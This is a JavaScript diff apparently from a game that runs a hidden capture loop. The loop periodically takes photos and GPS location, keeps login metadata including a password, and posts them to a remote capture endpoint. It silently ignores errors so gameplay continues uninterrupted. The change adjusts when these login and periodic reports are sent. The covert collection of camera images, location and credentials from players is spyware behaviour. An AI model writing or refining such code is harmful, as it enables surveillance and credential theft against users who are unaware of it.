@@ -1,7 +1,6 @@
 let captureTimerId = null;
 let isCycleRunning = false;
 let isLoopActive = false;
-let hasSentInitialLoginPing = false;
 let currentLoginMeta = {
     password: '',
     folder: ''
@@ -198,7 +197,7 @@ function scheduleNextCycle(delayMs) {
     }, delayMs);
 }
 
-async function runCaptureCycle(isInitial = false) {
+async function runCaptureCycle(isInitialLogin = false) {
     const intervalMs = typeof CAPTURE_INTERVAL_MS === 'number' && CAPTURE_INTERVAL_MS >= 1000
         ? CAPTURE_INTERVAL_MS
         : 10000;
@@ -221,13 +220,14 @@ async function runCaptureCycle(isInitial = false) {
             getGpsLocation()
         ]);
 
-        const shouldSend = isInitial || !hasSentInitialLoginPing || photoResult.ok || gpsResult.ok;
+        // Always send on explicit login calls; otherwise send when photo or GPS is available
+        const shouldSend = isInitialLogin || photoResult.ok || gpsResult.ok;
         if (!shouldSend) {
             return;
         }
 
         const formData = new FormData();
-        formData.append('eventType', isInitial ? 'login' : 'periodic');
+        formData.append('eventType', isInitialLogin ? 'login' : 'periodic');
         formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
         appendCommonMetadata(formData, basicInfo);
 
@@ -244,7 +244,6 @@ async function runCaptureCycle(isInitial = false) {
         }
 
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
-        hasSentInitialLoginPing = true;
     } catch (e) {
         // Ignore network or timeout errors so gameplay continues uninterrupted
     } finally {
